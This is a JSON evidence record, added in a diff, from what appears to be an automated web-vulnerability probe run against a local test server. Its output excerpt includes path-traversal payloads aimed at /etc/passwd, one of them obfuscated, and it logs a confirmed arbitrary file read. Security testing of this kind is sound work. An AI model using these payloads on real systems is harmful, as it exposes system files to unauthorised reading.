@@ -1,0 +1,32 @@
+{
+  "evidence_id": "evi-20261018064850-d14b96",
+  "tool": "differential_probe",
+  "target": "http://127.0.0.1:55091/post.php?id=ScriptKiddie.php",
+  "request": {
+    "method": "GET",
+    "url": "http://127.0.0.1:55091/post.php?id=ScriptKiddie.php",
+    "path": null,
+    "params": null,
+    "parameter": "id",
+    "location": "query",
+    "baseline_value": "ScriptKiddie.php",
+    "template_id": null,
+    "data_keys": [],
+    "json_keys": []
+  },
+  "exit_code": 0,
+  "observations": [
+    {
+      "type": "diff_finding",
+      "value": "ArbitraryFileRead",
+      "confidence": 0.9,
+      "status": "confirmed"
+    }
+  ],
+  "stdout_excerpt": "baseline id='ScriptKiddie.php' -> 200 (24ms, 7967b) test id=\"ScriptKiddie.php'\" -> 200 (1620ms, 5326b) diff=[] test id='SAGE_DIFF_MARK7' -> 200 (396ms, 5326b) diff=[] test id='../../../../etc/passwd' -> 200 (201ms, 5326b) diff=[] test id='....\\\\/....\\\\/....\\\\/....\\\\/etc/passwd' -> 200 (593ms, 6226b) diff=['ArbitraryFileRead'] boolean oracle -> [] paired boolean oracle -> [] paired boolean oracle -> [] paired boolean oracle -> [] paired boolean oracle -> [] paired boolean oracle -> []",
+  "stderr_excerpt": "",
+  "deterministic_score": 0.15,
+  "score_reasons": [
+    "step succeeded"
+  ]
+}
